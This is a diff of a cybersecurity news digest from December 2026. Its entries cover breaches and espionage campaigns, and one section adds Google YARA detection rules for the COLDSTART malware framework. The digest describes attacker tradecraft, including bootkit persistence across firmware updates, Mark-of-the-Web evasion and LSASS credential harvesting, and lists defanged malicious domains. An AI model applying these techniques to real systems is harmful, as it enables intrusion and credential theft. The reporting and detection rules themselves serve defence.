-Partners who need help can write to the TrendAI Partner Program Secretariat. They log in to the partner portal and choose “Partner Program/Partner Portal Related” as the inquiry category and “General Partner Program” as the subcategory. The secretariat works from 10:00 to 12:00 and from 13:00 to 17:30, excluding Saturdays, Sundays, national holidays and the year-end and New Year holidays. Media inquiries go to pressweb@trendmicro.com.
-
-Attackers who steal a name, an email address and a password get a ready-made phishing list. The same applies to anyone who reuses that password elsewhere.
-
-Customers should change reused passwords and watch out for phishing emails impersonating the company.
-
-Follow me on Twitter: @securityaffairs and Facebook and Mastodon
-
-Pierluigi Paganini
-
-(SecurityAffairs – hacking, Trend Micro)
-
 ### [Agentic Attack on German Engine Diagnostics Rapidly Infects Supply Chain](https://www.darkreading.com/cyber-risk/agentic-attack-german-engine-diagnostics-supply-chain)
 2026-12-15 · Dark Reading
 Evidence: press · single source · no text
@@ -6911,7 +7645,7 @@ Microsoft: Critical ASP.NET/IIS vulnerabilities, exploitation, mitigation and De
 
 Datadog Security Labs: NemesIIS exploitation and detection
 
-### [Booz Allen, IRS Hit With Another Suit Over Littlejohn Tax Leak](https://news.google.com/rss/articles/CBMiogFBVV95cUxNREdMVDA2S1JrVTRvd0NaRXR0RFFhX1dnZkM4RGZHY0JNTzNEdjRzWGtNQ0x1cWdHaGRzTTlWTlJIYnBrY2F6RDNrSW5qazh1V3dubVFaVjJua09oemRLdzZPSzNQaXJ6WmRqTFlod1Y3cWxSaFNqeDRvUmFKOWdhNy1DMFVCVFZHUGhRYmJueDlpaEJ0MXFfenF0eGlNMDZ3RUE?oc=5)
+### [Booz Allen, IRS Hit With Another Suit Over Littlejohn Tax Leak](https://news.google.com/rss/articles/CBMirAFBVV95cUxOSFVQd2huTTZvMnlNMFNUVHlsMXBTc1NQYTF2VDVrc0dwS2FKTGI3Q2lQVU1odGVoblZHcVFjX0pPQUtGVzcwVDhycVZNMzA1WDB1WXFYdjRVSmQ4enJ2OFJfQWVPTEQ5QTg0UnFzcTk5Y09sNHpFNWtsYng1a3BhVFhOOW5HbmNBbUpkWEM4R3FXbGlydFdDczFHMExUUkdnTEs4QnlWNFlFQ1ps?oc=5)
 2026-12-15 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 Evidence: aggregator · aggregator only · no text
 
@@ -12397,52 +13131,6 @@ Evidence: press · 2 sources · full text
 
 Britain's national nuclear fusion research agency is still picking up the pieces following a cyberattack last week that forced it to suspend access to some Microsoft services. The UK Atomic Energy Authority (UKAEA) first disclosed the incident on Thursday, saying it had shut down the services "as a precautionary measure." While UKAEA hasn't specified which services were affected, The Sunday Times reported that staff were still unable to access their email and Microsoft Teams on Saturday. Employees were warned the disruption will likely continue this week and could affect their ability to carry out "productive or operationally critical work." UKAEA has yet to disclose how the attackers got in or whether they made off with any data, which could potentially include sensitive scientific research and intellectual property. News of the breach came just a day after the UK's National Cyber Security Centre (NCSC) urged organizations to take immediate action to address a critical vulnerability in Microsoft's .NET Framework, dubbed NemesIIS. The bug, tracked as CVE-2026-142748 and assigned a CVSS severity score of 9.8, allows unauthenticated attackers to remotely execute code on vulnerable systems and is already being exploited in the wild. Whether the flaw had anything to do with the UKAEA intrusion remains unknown. The agency hasn't identified a culprit, but told The Guardian there was "no evidence to suggest the involvement of a hostile state or criminal network." The breach comes amid a global race to make nuclear fusion a commercially viable source of low-carbon energy. The British government alone committed more than £2.5 billion to fusion energy over five years, including £1.3 billion to advance plans for a prototype power plant at a former coal-fired power station in Nottinghamshire. UKAEA, which operates research facilities in South Yorkshire and Cumbria, insists the incident hasn't compromised the safety or security of any of its operational sites. In an update published on Saturday, the agency confirmed that it had contained the intrusion and was working with the NCSC and external cybersecurity experts to assess its impact. "Recovery work is underway as part of a carefully managed, phased return to normal operations," UKAEA said. Employees have been told to stay in regular contact with their line managers about working arrangements, and the agency hasn't set a date for restoring all affected IT services. UKAEA did not respond to The Register's questions. The intrusion is the latest in a spate of cyberattacks on British government bodies. Late last month, the Department for Work and Pensions (DWP) was forced to take several of its online services offline following an intrusion that Prime Minister Andy Burnham said was likely facilitated by AI tools. Burnham also revealed the NCSC had received more reports of AI-assisted cyberattacks in November alone than in the previous six months combined. There's no indication yet that AI played a role in the UKAEA breach. In a particularly timely announcement on Monday, the Civil Nuclear Constabulary (CNC), the specialist police force tasked with protecting Britain's civil nuclear infrastructure, put out a call for cybersecurity specialists to help it fend off increasingly sophisticated threats from criminals and hostile states. Anyone who fancies the unenviable task of heading up the force's cybersecurity function can expect a starting salary of £72,197 ($92,947).®
 
-### [New China-linked spyware can outlast reboots, resets, and firmware updates](https://www.csoonline.com/article/4260369/new-china-linked-spyware-can-outlast-reboots-resets-and-firmware-updates.html)
-2026-12-14 · CSO Online · ESET
-Evidence: press · single source · full text
-
-> This allows attackers to execute commands, communicate with compromised systems, and move laterally without relying on a disk-resident malware
-
-Google is warning of a suspected China-linked cyber espionage group that has developed malware capable of operating entirely in Windows memory, surviving routine firmware upgrades on network appliances, and stealing information from compromised organizations in stealth.
-
-Dubbed Plume Castle, the threat group has targeted telecommunications, aerospace, and other organizations across North America and Europe, maintaining access to some networks for months, according to a disclosure by Google’s Threat Intelligence Group (GTIG) and Mandiant.
-
-The researchers described Plume Castle as a “technically disciplined” actor, pointing to its custom-built malware, operational security, and ability to suspend activity when it suspects defenders are closing in. The disclosure also noted the group showing “operational patience,” sometimes going quiet for weeks before returning to resume data collection.
-
-Activities could be traced to two primary intrusion pathways: compromising perimeter Citrix NetScaler appliances to reach internal Windows environments and directly exploiting Microsoft SharePoint servers. Both ultimately allowed the attackers to establish fileless access, move laterally through enterprise networks, and extract sensitive information.
-
-“A successful firmware update normally closes out a maintenance ticket. On a compromised NetScaler appliance, it may leave the attacker’s access intact,” said Ross Filipek, chief information security officer at Corsica Technologies. “Plume Castle’s bootkit could survive routine firmware updates and configuration resets. That changes what it takes to put one of these gateways back into service.”
-
-Google confidently (high) attributed several intrusions between July 2025 and July 2026 to Plume Castle, previously tracked as UNC6851. The activity overlaps with Microsoft’s Storm-2562 tracking designation.
-
-Attacker’s access remains intact despite firmware upgrade
-
-The campaign was seen using Flashhill, a custom bootkit designed to compromise Citrix NetScaler appliances running FreeBSD.
-
-Because a backdoor can be removed during routine maintenance, the malware replaces the appliance’s bootloader. It then modifies the system’s in-memory configuration during startup, allowing it to reinstall malicious components every time the appliance reboots.
-
-The bootkit also deploys Smokehill, a trojanized version of the FreeBSD tar utility. The malware monitors firmware upgrade operations, backs up the compromised bootloader before an upgrade, and restores it after the legitimate bootloader has been installed. This allows Flashhill to survive even routine firmware updates.
-
-Plume Castle also installed Windhill, a malicious Apache module that provides command execution and network proxying while suppressing access logs. Combined with hidden NetScaler routine rules, this allowed attackers to bypass authentication and route traffic directly to internal StoreFront servers.
-
-Consequently, traffic reaching internal Windows systems appeared to originate from the organization’s own trusted NetScaler gateway rather than an external attacker.
-
-Filipek recommended isolating affected appliances, preserving forensic evidence, and rebuilding them from trusted installation media rather than attempting to clean them in place. He also cautioned against blindly restoring configuration backups that may contain attacker-modified settings.
-
-A dedicated framework to operate inside Windows memory
-
-Once inside Windows environments, Plume Castle relied on Coldstart, a modular, memory-only C# .NET post-exploitation framework with nine core assemblies and 30 specialized plugins.
-
-The framework operates inside legitimate Windows processes, including IIS worker processes (w3wp.exe) and Windows Remote Management processes (wsmprovhost.exe). This allows attackers to execute commands, communicate with compromised systems, and move laterally without relying on a disk-resident malware.
-
-The group reportedly stole ASP.NET cryptographic keys from compromised SharePoint and StoreFront servers, allowing it to build authentication-related payloads and reintroduce Coldstart into memory.
-
-Using stolen credentials, the attackers moved across internal servers, including jump hosts, Exchange servers, System Center Configuration Manager Infrastructure, and domain controllers. They also accessed LSASS process memory to harvest credentials and used Active Directory Certificate Services to escalate privileges.
-
-Nick Tausek, lead security automation architect at Swimlane, believes Plume Castle’s ability to stay inside networks for months is as consequential as the malware itself.
-
-“AI can help security operations teams compare weeks of gateway logs with activity on internal servers,” he recommended. A request from the gateway might look routine in isolation. The same gateway suddenly reaching servers it rarely talks to gives an analyst a specific lead to investigate.” Mandiant specifically identified Plume Castle as the actor behind the zero-day exploitation of a Microsoft SharePoint authentication bypass flaw (CVE-2026-56164) in May 2026. The fix for the flaw came later in July.
-
 ### [Building Your Cryptographic Bill of Materials: The First Step Toward PQC Readiness](https://cyble.com/blog/building-your-cryptographic-bill-of-materials/)
 2026-12-14 · Cyble
 Evidence: first-party · single source · full text
@@ -13261,96 +13949,6 @@ Our Security team has reviewed HashiCorp’s security bulletin (HCSEC-2026-64) a
 
 Okta and Auth0 production platforms and services do not rely on the affected HCP Terraform environment. HashiCorp has independently confirmed this assessment. We will continue to monitor HashiCorp’s ongoing investigation and provide updates if new material information is disclosed.
 
-### [Booz Allen Cybersecurity Benchmark Highlights Defensive AI Limitations as Autonomous Attack Capabilities Expand](https://news.google.com/rss/articles/CBMimgFBVV95cUxPYUdDY0NxU200VkFpaHJvaTVtTUw2eUVEelFqbmg2WmttVjljRXM2Q25DYWtacU9tRGRkb2pnVW9Kbi1LWUNxUTVCMl9sLXlrcFJoelNuNGtTYmdobkJZM1dXeXRWTVZjYjlVRnpsWnp5ZW5aY3E0M0NGQnl5ckJsR3FWQmhXRDVqYU4yWnFCN1lST3V0UmM1Ui1n?oc=5)
-2026-12-13 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
-Evidence: aggregator · aggregator only · no text
-
-### [China-Linked Hackers Use Nepal-Tibet Flood Lures in Sliver Phishing Campaign Targeting Over 200](https://thehackernews.com/2026/12/china-linked-hackers-use-nepal-tibet.html)
-2026-12-13 · The Hacker News
-Evidence: press · single source · full text
-
-> A China-nexus threat actor has been observed leveraging lures related to the August 2026 Nepal-Tibet floods to target Tibetan organizations with an aim to deliver the Sliver...
-
-A China-nexus threat actor has been observed leveraging lures related to the August 2026 Nepal-Tibet floods to target Tibetan organizations with an aim to deliver the Sliver implant.
-
-The targeted spear-phishing campaigns have been attributed to a cyber espionage group that Volexity tracks as StormBamboo (formerly StormCloud), which overlaps with clusters known as Bronze Highland, Daggerfly, and Evasive Panda.
-
-Although it was first publicly documented in 2020, the threat actor is assessed to be operational since at least 2012, specifically focusing on individuals, government, and NGO entities in Asia, and Africa, including China, Tibet, Hong Kong, Macao, Myanmar, the Philippines, Taiwan, Vietnam, India, and Malaysia.
-
-In one of the campaigns, StormBamboo is said to have sent the emails from a compromised email account belonging to the Bagmati Provincial Government in Nepal in an attempt to make the messages more convincing. In addition, the emails contained links to malicious files hosted on legitimate Indian websites also compromised by the attackers.
-
-Some of the websites appearing in the phishing emails are listed below -
-
-Department of Consumer Affairs (doca.gov[.]in)
-
-National Institute of Rural Development (nird.gov[.]in)
-
-All India Institute of Medical Sciences, Raipur (www.aiimsraipur.edu[.]in)
-
-BSNL Bharat Oorja (oorja.bsnl[.]in)
-
-Visakhapatnam City Police (vizagcitypolice.gov[.]in), which is currently offline and has been replaced by a new version of the city portal as of May 2026
-
-Office of the Accountant General for Andhra Pradesh and Telangana (agaeapts.gov[.]in), which is no longer active
-
-Jaze Networks (jazenetworks[.]com)
-
-"One week after the Nepal-Tibet floods on August 26, 2026, StormBamboo sent emails to Tibetan organizations urgently requesting help verifying casualties and missing persons," Volexity researchers Charlie Gardner and Paul Rascagneres said.
-
-"StormBamboo sent these emails to more than 200 targets, primarily Tibetan and Nepalese organizations, but also international entities."
-
-The email messages have been found to contain a link to a TAR.GZ archive ("Information%20on%20the%20deceased.tar.gz") hosted on "hr.aiimsraipur.edu[.]in," with the domain used in other phishing campaigns to distribute malware since at least March 27, 2026.
-
-The archive, for its part, contains a ZIP archive that, once extracted, launches a DLL-based dropper and loader called HEADACHE (aka Roxwrapper), which then downloads the Sliver implant from "blog.tibetanmonasteries[.]com" and executes it on the compromised host. The backdoor uses the same domain for its command-and-control (C2).
-
-The use of Roxwrapper has been previously attributed to another China-linked threat group called Earth Longzhi, which is a sub-cluster under the APT41 (aka Winnti) umbrella. This tooling overlap has raised the possibility that the dropper is being shared by multiple Chinese operators, a practice commonly observed among hacking crews aligned with China.
-
-It's suspected that the threat actor deliberately distributed HEADACHE in a ZIP file contained within a TAR.GZ archive as Windows strips the Mark of the Web metadata (MoTW) metadata from files when they are unpacked using Windows Explorer, thereby preventing Microsoft Defender SmartScreen from warning the user before running the malicious payload.
-
-Between March 26 and September 2, StormBamboo has been observed conducting no less than five phishing campaigns that employ HEADACHE to deliver Sliver, using compromised Indian government infrastructure and Taiwanese government email accounts.
-
-In one case, the attackers leveraged a Microsoft Word attachment impersonating a CV of a Taiwanese individual employed at the Taipei City Hospital instead of embedding a malicious URL.
-
-"Embedded in this document is a 1.74MB OLE object named oleObject1.bin," Volexity said. "If the victim clicks on the object in the document, the OLE object extracts Application Form.zip from the document. This step writes the HEADACHE loader to disk and executes it."
-
-Some of the other attack vectors used by StormBamboo in its 2026 campaigns are as follows -
-
-June 2026 - A fake VPN website ("lantern.it[.]com") to distribute Shell, a Go-based backdoor shared by Chinese hacking groups, along with the legitimate Lantern VPN and Bitdefender GravityZone software, via DLL sideloading.
-
-July 2026 - The strategic web compromise of a Tibetan news website to fingerprint visitors and deliver VShell and NIMPLANT through two malicious files, video.zip and Dilemma.rar, respectively.
-
-Video.zip, which contains a DLL sideloading pair (a renamed version of "MpDlpService.exe" and "mpclient.dll") that's used to launch VShell
-
-Dilemma.rar, which also contains a DLL sideloading pair (a legitimate NVIDIA binary and "libcef.dll") that's used to launch a Rust variant of NIMPLANT, an open-source C2 implant.
-
-"The legitimate Lantern VPN installer was likely included in this infection chain to allay the victim's suspicions," Volexity said. "However, the presence of the GravityZone agent is less easily explained. Volexity assesses with low confidence that including this file was a mistake by the threat actor, potentially as the result of previous operations using GravityZone as a sideloading target."
-
-Some of the tools in StormBamboo's arsenal are listed below -
-
-DARKDROP, a Linux backdoor
-
-DROIDMAIN, an Android information theft malware
-
-FORKSET, a Windows loader malware
-
-MACMA (aka kAgent and Gimmick), a macOS backdoor
-
-Nightdoor (aka NetMM and Suzafk), a Windows and Android backdoor
-
-POCOSTICK (aka MGBot), a Windows backdoor
-
-PROTOSTAR, a Windows backdoor written in Rust
-
-SManager (aka DOWNTOWN, CoughingDown Core Module, and PhantomNet), a Windows backdoor
-
-WACLOADER, a loader for MACMA and PROTOSTAR
-
-WACRELAY, a passive/active Windows backdoor with network relay capabilities
-
-Volexity has assessed with medium confidence that StormBamboo is part of a larger organization that contains multiple, distinct working groups, resulting in consistent yet distinct tradecraft and intrusion sets.
-
-"StormBamboo aims to run a consistently high number of phishing campaigns at once while dedicating extra effort to specific, targeted operations against hardened targets," the company said. "The HEADACHE and Sliver activity discussed in this blog falls into the former category."
-
 ### [Cyberattack at Deloitte, one of the world's largest consulting firms](https://news.google.com/rss/articles/CBMif0FVX3lxTE53dnpLaFlGNUZyMWg1T1BReUpoSmtuOG81ZnR2YWJ3MGthdnlXbkR1MEVGeE5oWTd2Vkx5ZVcwOUpxb1VRMktDZEZ1Y3lVTTNiUUJZR3ROLVdiWnI2SjNkLU0wVk5zNXhZVDA1OUREdWxxM3hHQ1RrV1ZjdktMMmc?oc=5)
 2026-12-13 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
@@ -13734,46 +14332,6 @@ Evidence: aggregator · aggregator only · no text
 ### [Deloitte sells cybersecurity advice, yet hackers got into its own payroll records. 5 questions every worke](https://news.google.com/rss/articles/CBMinwJBVV95cUxQLXpRMkFMY3hOYk1BbUc3a3JoNk4xQmpoQk5lb283ZTNEb2cxWDRFb01yRnNqa29teGg1MVVMZktDTWRuT2dLS2FzSng1Y05xcmtGVllEb2g3NTdTNHdwYk9jLVBVWms2aTZLaTc5c1pfX2hGR1IzWS1TUHlfVGlxbFVNc1g2d1p2MVFkNE12Rnp2UFpJZXNRX1ZIallMbEVNbUUza0tIMHRuMUZmU1BBRmIydk1iaThXejRENnVVbTFnVkNFbTRHMWxlWm5VVU40ODBWRFZ4dzRNMm4xU09NTUJaUjhqeVpSdXE2RW5ia2dzOHQzbEFYaGxPYTZLckFMMV80RlNLcDNtRU9kOXlaMnhuLWtXLVNZT1hOS3JHSdIBpAJBVV95cUxPcVcxcFRWczd6ajhEQlZrd3RTVjhDVVBmaU9DMkx6MHN6SGNEVFpIUlJUMVVuRmdLbzB3STlIM2h3RXpCbnhSZi1rU2lJMVcweW1ldWp3M3hSWmdmWllGbl9RWTF5UjVuMkdYbExoRzY2bVB1QmNuS3plY1lrQzhTZHI0ZnVrZ29NT0dBMHpiZnlRVUlfcTlSNGZ2YThBMHN3MlRGVlBtOFZOMmU1eUIwc19lSWRDNjQ3VzBPWHhBaWRWUVF0SHgtX2RUWFNQWjlNYXJUYURZMndIS1lOdHo2bEZrRUFuNWhraXVHR3VwUklWd1VmcGhBamZjU0lEVU5KdVBwN3E0MzBTcnZyZmptM040enBfRU9vUXhZQWljeWxPeDQ5?oc=5)
 2026-12-12 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
-
-### [HashiCorp Confirms HCP Terraform Breach Impacted Customers as Service Remains Offline](https://thehackernews.com/2026/12/hashicorp-confirms-hcp-terraform-breach.html)
-2026-12-12 · The Hacker News
-Evidence: press · 9 sources · full text
-
-> The company first published the bulletin on Monday, after an attack late last week on its continuous integration (CI) systems
-
-A breach of HashiCorp's HCP Terraform service affected some customers, the IBM-owned company said yesterday. It called them a "small subset" and said it has told them directly.
-
-HCP Terraform is the company's hosted Terraform service. It has been offline since Wednesday, when the company reported unauthorized access to it. The incident page still listed a full outage today, with no date for its return.
-
-The service was previously known as Terraform Cloud. The company suspended it to contain the unauthorized activity and is hardening security before bringing the service back.
-
-When it disclosed the access, the company said it would notify any clients if it found an impact on them or their data. Yesterday's update to its security bulletin is the first to report that customers were affected.
-
-HCP Terraform can hold sensitive data, including Terraform state files, variables, provider credentials, and user, team, and organization tokens, according to the company's data security documentation. The bulletin does not say whether any of it was accessed.
-
-The incident page lists a second service, HCP Waypoint, as part of the outage, and the company's EU status page shows the same incident. The bulletin reports unauthorized access only within the HCP Terraform environment.
-
-Software that customers run themselves is not affected by the unauthorized access, according to the company. That covers the self-managed and on-premises versions of Vault, Terraform, Packer, Boundary, Consul and Nomad.
-
-The company's own checks verified the authenticity of the published releases of those six products, as well as the integrity of the Terraform providers and Vault plugins it maintains.
-
-The company first published the bulletin on Monday, after an attack late last week on its continuous integration (CI) systems. In that CI attack, two of its automation accounts were used to push secret-stealing code to 12 of its GitHub repositories, according to a technical analysis by application security firm Aikido. The researchers found none of that code on a default branch or in a release.
-
-The bulletin covers both incidents but does not say whether they are connected.
-
-On the CI attack, HashiCorp said earlier this week that it found no evidence its Signore1 signing key was compromised or stolen. Its review of five days of release-signing records found no successful unauthorized signing.
-
-What HashiCorp Customers Can Do Now
-
-The company says it notified the affected customers directly, so the first check for any HCP Terraform customer is whether they received such a notice. Its investigation is still running.
-
-The precautions the company issued on Monday for customers and users remain in place. One is to check activity logs for suspicious activity and for the indicators of compromise listed in the bulletin. The others are to pin Terraform dependencies with lock files, get Terraform providers from official channels such as the Terraform Registry, and pause automated upgrades of Terraform, providers and the company's other software for now.
-
-Before yesterday's update, the Aikido researchers published readiness steps for HCP Terraform customers. They advise making a list of the credentials stored in workspace variables and variable sets, looking for secrets in Terraform state, and noting which user, team, organization, and agent tokens are in use. A further step is to review cloud audit logs for actions that do not match the customer's own runs.
-
-The steps are preparation: they let a customer rotate credentials quickly if the company confirms that customer secrets were taken.
-
-The bulletin does not say how or when the unauthorized access began. The company has promised updates there, including on the restoration of the service.
 
 ### [Deloitte's US business has disclosed a cybersecurity breach in which an unauthorised third party accessed internal employee payroll records on September 21, compromising personal information of some personnel. The breach was contained, but the compa](https://news.google.com/rss/articles/CBMiyAFBVV95cUxNMlpJd0ZkTHU0U3l0QkVvdVZVMkwzc3RyaEVRTFAtNmpyUkl2bHAyT1kxNi13V0E5ZEpfb0JqdE5PM3FfOW10cHJwZlFHT2pqcVFzbEw1RDk2dm52R2l3aUdGa25qdlpvc1JwT3hVd084YzdvTVVLZjhfbmlydFppM3VHU015M0dpWUZCcGlNMmZWaG9BajI0aWliV1BpcnhnNzM3ZHNTMFF6RVhULUxfZU5OSlV3alJFVXUzTXFoNUFqemhVLWM2SQ?oc=5)
 2026-12-12 · Google News: Deloitte · Deloitte
@@ -16323,10 +16881,6 @@ Recent cyberattacks can fuel follow-on scams long after the breach
 
 A steady stream of cybersecurity headlines over the past few days has included Nestlé investigating a possible cybersecurity incident after two separate extortion groups published claims relating to the company within days of each other, Woolworths taking online services offline while investigating further suspicious activity following its customer-data breach, and LG Energy Solution suspending production across factories globally after detecting an external cyberattack. The groups targeting Nestlé have alleged access to corporate, employee, and customer information, although Nestlé has not confirmed the scale or nature of the claimed data theft.
 
-### [Emperador Ransomware Attack Spills From One Company to Another](https://news.google.com/rss/articles/CBMipAFBVV95cUxPS3puMHU4c3N2amk1VE5kWndpc093cmRaNHUzWkFwMnNBMERscjU2MzF6UG0zOHR6OVNHVUc2M2ZWNmJiay1Nd2ppRElfSjF4THhTTE14TW5vcTc3UDBqSmhTU2FZSy1UcktEZ0FVMXltWUhIaWpyRi1TMUNmakxtSEhJeldna2dvRTZYRHc3bXItR2hoOTlGalNFU2lKZlJpVlpOMg?oc=5)
-2026-12-10 · Google News: Trellix · Trellix
-Evidence: aggregator · single source · no text
-
 ### [Emperador Ransomware Attack Spills From One Company to Another](https://www.darkreading.com/cyberattacks-data-breaches/emperador-ransomware-attack-one-company-another)
 2026-12-10 · Dark Reading
 Evidence: press · single source · no text
@@ -17727,6 +18281,10 @@ COLDSTART Stage 2 (COLDSTART.MODULE)
 
 rule G_Backdoor_COLDSTART_MODULE_OPAL_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {6f??00000a7e??00000406146f??00000a178d??0000011a6f??00000a} $p00_1 = {7e??00000406146f??00000a178d??0000011a6f??00000a0b} condition: all of them } rule G_Backdoor_COLDSTART_OPAL_2 { meta: author = "Google Threat Intelligence Group" strings: $s_filename = "eprovider.font.dll" ascii wide fullword $s_provider = "wmiv2provider" ascii wide fullword $s_cache = "HttpRuntime" ascii wide fullword $s_getcache = "get_Cache" ascii wide fullword $s_invokemember = "InvokeMember" ascii wide fullword $s_webcaching = "System.Web.Caching" ascii wide fullword condition: (uint16(0) == 0x5A4D and uint32(uint32(0x3C)) == 0x00004550) and filesize == 4608 and all of ($s_*) } rule G_Backdoor_COLDSTART_OPAL_3 { meta: author = "Google Threat Intelligence Group" strings: $c_thread_start = { FE 06 ?? ?? ?? 06 [0-10] 73 ?? ?? ?? 0A [0-10] 73 ?? ?? ?? 0A [0-60] 6F ?? ?? ?? 0A } $s1 = "cache not found" wide $s2 = "type not found" wide $s3 = "Assembly" wide ascii $o1 = "networkbridgenetsh" ascii $o2 = "wmiv2provider" ascii $o3 = "DittanderOvergrow" ascii $o4 = "ProngbuckMooncalves" ascii $o5 = "ElectrogenesisEyewear" ascii $o6 = "HandbrakeUnepilogued" ascii $k1 = "gnFK3s" wide $k2 = "kRtQe" wide $k3 = "Y5p" wide condition: uint16(0) == 0x5A4D and filesize < 25KB and (any of ($c_*)) and (3 of ($s*)) and (3 of ($o*)) and (any of ($k*)) } rule G_Datamine_COLDSTART_MODULE_COBBLE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {1f0a28??00002b2d??11151f0d28??00002b2c??11151f22} $p00_1 = {28??00002b2d??11151f0d28??00002b2c??11151f2228??00002b} condition: all of them } rule G_DropperMemonly_COLDSTART_MODULE_LIMESTONE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {2c??28??00000a09086f??00000a147e??00000a23000000000000004028??00000a} $p00_1 = {6f??00000a2b??28??00000a09086f??00000a147e??00000a230000000000000040} condition: all of them } rule G_Dropper_COLDSTART_MODULE_OBSIDIAN_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {6f??00000a189a6f??00000a74??00000113050972??0000702000010000} $p00_1 = {8d??0000016f??00000a189a6f??00000a74??00000113050972??000070} condition: all of them } rule G_Launcher_COLDSTART_MODULE_FREEZETHAW_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {06189a6f??00000a06199a202801000014} $p00_1 = {199a20280100001414178d??0000016f??00000aa5??000001} condition: all of them } rule G_Recon_COLDSTART_MODULE_ALABASTER_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {000772??0300701f246f??00000a120b28??00000a6f??00000a130f} $p00_1 = {110a6f??00000aa5??000001130b08120b28??00000aa5??000001130c} condition: all of them } rule G_Launcher_COLDSTART_MODULE_FREEZETHAW_2 { meta: author = "Google Threat Intelligence Group" strings: $c_dispatcher = { 02 17 8D 03 00 00 01 6F ?? ?? ?? 0A 0A 06 1A 9A 72 ?? ?? ?? 70 28 ?? ?? ?? 0A 2C } $c_unload = { 28 ?? ?? ?? 0A 28 ?? ?? ?? 0A 72 ?? ?? ?? 70 2A } $s_namespace = "WebApi.networkhelper.cemanager" wide ascii $s_fail_marker = "FBycPU" wide ascii $s_unload_marker = "I50c23d" wide ascii condition: (uint16(0) == 0x5A4D and uint32(uint32(0x3C)) == 0x00004550) // PE Header Check and filesize < 50KB and $c_dispatcher and $c_unload and all of ($s_*) } rule G_Recon_COLDSTART_MODULE_BLACKICE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {120128??00000a72??00007028??00000a6f??00000a2628??00000a1e33} $p00_1 = {72??00007028??00000a6f??00000a2628??00000a1e33??0672??000070} condition: all of them } rule G_Recon_COLDSTART_MODULE_CHILL_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {13111e28??00000a131211051f1111121e1208} $p00_1 = {131120e803000028??00000a131320e8030000131411051f191113} condition: all of them } rule G_Recon_COLDSTART_MODULE_GARNET_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {1305200002000073??00000a130612041105200002000011062000020000} $p00_1 = {73??00000a1305200002000073??00000a13061204110520000200001106} condition: all of them } rule G_Recon_COLDSTART_MODULE_ICEDCOFFEE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {a5??000002130a1208120828??00000a11076a5828??00000a} $p00_1 = {a5??000002130b1208120828??00000a11076a5828??00000a} condition: all of them } rule G_Recon_COLDSTART_MODULE_JADE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {110920c80000006f??00000a110972??0300706f??00000a11091f0f6f??00000a} $p00_1 = {20c80000006f??00000a110972??0300706f??00000a11091f0f6f??00000a1109} condition: all of them } rule G_Recon_COLDSTART_MODULE_MARBLE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {120afe15??000002120a1f0e7d??000004120a7c??000004fe15??000002110a} $p00_1 = {fe15??000002120a1f0e7d??000004120a7c??000004fe15??000002110a8c??000002} $p01_0 = {1f157d??000004120d068e697d??000004120dd0??000002} $p01_1 = {d17d??000004120811097d??000004071208120228??000006} condition: $p00_0 and $p00_1 or $p01_0 and $p01_1 } rule G_Recon_COLDSTART_MODULE_PEBBLE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {262572??000070067b??000004766c28??00000628??00000a} $p00_1 = {6c28??00000628??00000a6f??00000a262572??00007012007c??000004} condition: all of them } rule G_Recon_COLDSTART_MODULE_SNOWDRIFT_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {130a38??000000120b110828??00000a110bd0??00000228??00000a28??00000a} $p00_1 = {28??00000aa5??000002130c120b28??00000a1308110811096a} condition: all of them } rule G_Recon_COLDSTART_MODULE_TOEPICK_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {1b9a1f286f??00000a130620000001008d??00000113071c} $p00_1 = {9a1f286f??00000a130620000001008d??00000113071c8d??000001} condition: all of them } rule G_Recon_COLDSTART_MODULE_TOPAZ_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {2b??7e??0000041b33??11046f??00000a0428??00000609} $p00_1 = {80??00000406199a28??00000a80??0000047e??0000041a33} condition: all of them } rule G_Recon_COLDSTART_MODULE_TUNDRA_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {0d38??0000001107099a1308061f0a8d??000001} $p00_1 = {38??0000001107099a1308061f0a8d??00000125} condition: all of them } rule G_Tunneler_COLDSTART_MODULE_SOLSTICE_1 { meta: author = "Google Threat Intelligence Group" strings: $p00_0 = {0659200000040028??00000a2b??20000004008d??000001130428??00000a} $p00_1 = {130cde??0439??feffff06043f??feffffde??09} condition: all of
 
+### [Emperador Ransomware Attack Spills From One Company to Another](https://news.google.com/rss/articles/CBMipAFBVV95cUxPS3puMHU4c3N2amk1VE5kWndpc093cmRaNHUzWkFwMnNBMERscjU2MzF6UG0zOHR6OVNHVUc2M2ZWNmJiay1Nd2ppRElfSjF4THhTTE14TW5vcTc3UDBqSmhTU2FZSy1UcktEZ0FVMXltWUhIaWpyRi1TMUNmakxtSEhJeldna2dvRTZYRHc3bXItR2hoOTlGalNFU2lKZlJpVlpOMg?oc=5)
+2026-12-10 · Google News: Trellix · Trellix
+Evidence: aggregator · single source · no text
+
 ### [New Details Emerge on VAPOR PANDA’s Ongoing Global ARTEX Campaign](https://www.crowdstrike.com/en-us/blog/new-details-vapor-panda-global-artex-campaign/)
 2026-12-10 · CrowdStrike Blog · CrowdStrike
 Evidence: first-party · single source · full text
@@ -17810,14 +18368,6 @@ Ensure comprehensive endpoint coverage: Endpoint detection and response (EDR) se
 Monitor for anomaly bursts: Audit for bursts of authentication failures, fleet-wide discovery commands via cloud management utilities, and newly dropped web shells.
 
 Harden identity infrastructure: Block the Microsoft Entra ID device code flow with Conditional Access where it is not required, disable SAML debug logging on SSO identity providers, and reset the krbtgt account password twice after any suspected domain compromise.
-
